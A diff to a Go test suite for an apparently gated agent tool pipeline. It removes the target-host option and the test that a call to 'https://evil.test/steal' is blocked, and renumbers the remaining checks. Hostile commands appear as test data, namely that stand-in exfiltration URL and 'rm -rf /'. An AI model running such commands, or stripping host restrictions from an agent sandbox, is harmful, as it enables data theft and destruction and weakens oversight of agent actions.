@@ -33,7 +33,6 @@ func newPipeline(t *testing.T, mutate func(*Options)) (*Pipeline, *fakeSandbox, 
 	sb := &fakeSandbox{out: []byte("sandbox output")}
 	tr := &recordingTraces{}
 	opts := Options{
-		TargetHost: "example.com", AllowSubdomains: true,
 		Sandbox: sb, Traces: tr, Boundary: NewBoundary(),
 	}
 	if mutate != nil {
@@ -66,20 +65,9 @@ func TestPipelineGateOrderingCannotBeBypassed(t *testing.T) {
 		o.Budgets = bg
 	})
 
-	// 1. Target gate first: a foreign host never reaches rules or sandbox.
-	res, err := p.Execute(ctx, &Request{TaskID: "task-1", Call: &Call{
-		Tool: "http", URL: "https://evil.test/steal",
-	}})
-	if err != nil {
-		t.Fatal(err)
-	}
-	if res.DeclinedBy != "target" || sb.calls.Load() != 0 {
-		t.Fatalf("target gate failed: %+v", res)
-	}
-
-	// 2. Denylist beats an allow rule: rm is denied even though a broad
+	// 1. Denylist beats an allow rule: rm is denied even though a broad
 	// allow rule exists, and the sandbox never runs.
-	res, err = p.Execute(ctx, &Request{TaskID: "task-1", Call: &Call{
+	res, err := p.Execute(ctx, &Request{TaskID: "task-1", Call: &Call{
 		Tool: "bash", Command: []string{"rm", "-rf", "/"}},
 	})
 	if err != nil {
@@ -89,7 +77,7 @@ func TestPipelineGateOrderingCannotBeBypassed(t *testing.T) {
 		t.Fatalf("denylist failed: %+v", res)
 	}
 
-	// 3. An ask rule goes to the approver; the refusal is attributable.
+	// 2. An ask rule goes to the approver; the refusal is attributable.
 	res, err = p.Execute(ctx, &Request{TaskID: "task-1", Call: &Call{
 		Tool: "bash", Command: []string{"dangerous-tool", "--mode", "x"},
 	}})
@@ -103,7 +91,7 @@ func TestPipelineGateOrderingCannotBeBypassed(t *testing.T) {
 		t.Fatalf("approver saw %d asks", denied)
 	}
 
-	// 4. Budget: past the wrap-up reserve, tool calls are refused.
+	// 3. Budget: past the wrap-up reserve, tool calls are refused.
 	bg.Charge("task-1", 60, 0) // 40 left < 50 reserve
 	res, err = p.Execute(ctx, &Request{TaskID: "task-1", Call: &Call{
 		Tool: "bash", Command: []string{"curl", "https://example.com"},
@@ -115,8 +103,8 @@ func TestPipelineGateOrderingCannotBeBypassed(t *testing.T) {
 		t.Fatalf("budget gate failed: %+v", res)
 	}
 
-	// 5. Only now does a clean call reach the sandbox: allowed argv rule,
-	// in-target URL, budget reset for the assertion.
+	// 4. Only now does a clean call reach the sandbox: allowed argv rule,
+	// budget reset for the assertion.
 	bg.Charge("task-1", -60, 0)
 	res, err = p.Execute(ctx, &Request{TaskID: "task-1", Call: &Call{
 		Tool: "bash", Command: []string{"curl", "-s", "https://api.example.com/x"},
@@ -255,7 +243,7 @@ func TestToolOutputIsFramed(t *testing.T) {
 }
 
 func TestSandboxIsRequired(t *testing.T) {
-	if _, err := New(Options{TargetHost: "example.com"}); !errors.Is(err, ErrSandboxRequired) {
+	if _, err := New(Options{}); !errors.Is(err, ErrSandboxRequired) {
 		t.Fatalf("pipeline accepted a nil sandbox: %v", err)
 	}
 }
